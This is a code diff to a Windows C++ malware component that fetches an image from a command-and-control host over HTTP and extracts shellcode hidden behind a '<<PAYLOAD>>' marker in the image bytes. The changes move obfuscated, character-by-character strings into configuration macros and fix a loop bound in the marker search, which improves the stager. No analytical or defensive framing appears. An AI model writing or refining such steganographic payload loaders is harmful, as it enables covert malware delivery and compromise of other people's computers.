@@ -1,6 +1,7 @@
 #include "Steganography.h"
 #include <windows.h>
 #include <stdio.h>
+#include "Utils/config.h"
 #include "crt/Mystring.h"
 #include "network/network.h"
 #include "Utils/obfuscate.h"
@@ -9,19 +10,8 @@
 
 ImageInfo GetImage(const wchar_t* C2_HOST, const INTERNET_PORT C2_PORT) {
     ImageInfo image;
-    wchar_t path[10];
-    path[0] = L'/';
-    path[1] = L't';
-    path[2] = L'e';
-    path[3] = L's';
-    path[4] = L't';
-    path[5] = L'.';
-    path[6] = L'j';
-    path[7] = L'p';
-    path[8] = L'g';
-    path[9] = L'\0';
 
-    MyString response = HttpGet(C2_HOST, path, C2_PORT, true);
+    MyString response = HttpGet(C2_HOST, STAGE_PATH, C2_PORT, true);
     if (response.empty()) {
         return image;
     }
@@ -39,28 +29,15 @@ ImageInfo ExtractShellCode(const Vector<BYTE>& ImageBlob) {
         return result;
     }
 
-    char marker[12];
-    marker[0]  = '<';
-    marker[1]  = '<';
-    marker[2]  = 'P';
-    marker[3]  = 'A';
-    marker[4]  = 'Y';
-    marker[5]  = 'L';
-    marker[6]  = 'O';
-    marker[7]  = 'A';
-    marker[8]  = 'D';
-    marker[9]  = '>';
-    marker[10] = '>';
-    marker[11] = '\0';
-
-    size_t markerLen = 11;
+    const char* MARKER = PAYLOAD_MARKER;
+    const size_t markerLen = 11;
     size_t markerPos = 0;
     bool found = false;
 
-    for (size_t i = 0; i < ImageBlob.size() - markerLen; ++i) {
+    for (size_t i = 0; i + markerLen <= ImageBlob.size(); ++i) {
         bool match = true;
         for (size_t j = 0; j < markerLen; ++j) {
-            if (ImageBlob[i + j] != (BYTE)marker[j]) {
+            if (ImageBlob[i + j] != (BYTE)MARKER[j]) {
                 match = false;
                 break;
             }
